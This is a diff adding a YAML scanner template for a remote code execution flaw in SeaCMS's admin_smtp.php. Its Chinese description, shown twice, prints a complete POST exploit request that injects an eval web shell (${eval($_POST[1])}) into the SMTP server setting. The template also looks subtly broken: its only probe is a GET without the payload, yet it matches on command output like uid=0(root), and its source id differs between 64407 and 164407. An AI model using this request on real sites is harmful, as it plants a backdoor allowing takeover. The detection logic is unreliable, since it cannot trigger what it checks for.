@@ -1,0 +1,115 @@
+Id:
+VulnIde: 'vuln-Tss-20058'
+Name: '海洋CMS后台admin_smtp.php存在远程代码执行漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/at1fcg/admin_smtp.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】海洋CMS后台admin_smtp.php存在远程代码执行漏洞
+  
+  【复现要点（语料节选）】
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /at1fcg/admin_smtp.php?action=set HTTP/1.1
+  Host: 127.0.0.12
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:127.0) Gecko/20100101 Firefox/127.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, deflate, br
+  Content-Type: application/x-www-form-urlencoded
+  Content-Length: 192
+  Origin: http://127.0.0.12
+  Connection: close
+  Referer: http://127.0.0.12/at1fcg/admin_smtp.php
+  Cookie: PHPSESSID=rcejd2jps1jcrv8gdoumqmf71k
+  Upgrade-Insecure-Requests: 1
+  Sec-Fetch-Dest: iframe
+  Sec-Fetch-Mode: navigate
+  Sec-Fetch-Site: same-origin
+  Sec-Fetch-User: ?1
+  Priority: u=4
+  smtpserver=${eval($_POST[1])}&smtpserverport=&smtpusermail=12345%40qq.com&smtpname=%E6%B5%B7%E6%B4%8B%E5%BD%B1%E8%A7%86%E7%BD%91&smtpuser=12345%40qq.com&smtppass=123456789&smtpreg=off&smtppsw=
+  %3C/pre%3E
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-64407）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=164407
+  https://github.com/ibaiw/2024Hvv
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 海洋CMS后台admin_smtp.php存在远程代码执行漏洞
+    Description: |
+      【语料描述】海洋CMS后台admin_smtp.php存在远程代码执行漏洞
+      
+      【复现要点（语料节选）】
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /at1fcg/admin_smtp.php?action=set HTTP/1.1
+      Host: 127.0.0.12
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:127.0) Gecko/20100101 Firefox/127.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, deflate, br
+      Content-Type: application/x-www-form-urlencoded
+      Content-Length: 192
+      Origin: http://127.0.0.12
+      Connection: close
+      Referer: http://127.0.0.12/at1fcg/admin_smtp.php
+      Cookie: PHPSESSID=rcejd2jps1jcrv8gdoumqmf71k
+      Upgrade-Insecure-Requests: 1
+      Sec-Fetch-Dest: iframe
+      Sec-Fetch-Mode: navigate
+      Sec-Fetch-Site: same-origin
+      Sec-Fetch-User: ?1
+      Priority: u=4
+      smtpserver=${eval($_POST[1])}&smtpserverport=&smtpusermail=12345%40qq.com&smtpname=%E6%B5%B7%E6%B4%8B%E5%BD%B1%E8%A7%86%E7%BD%91&smtpuser=12345%40qq.com&smtppass=123456789&smtpreg=off&smtppsw=
+      %3C/pre%3E
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-64407）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-64407)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-64407). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
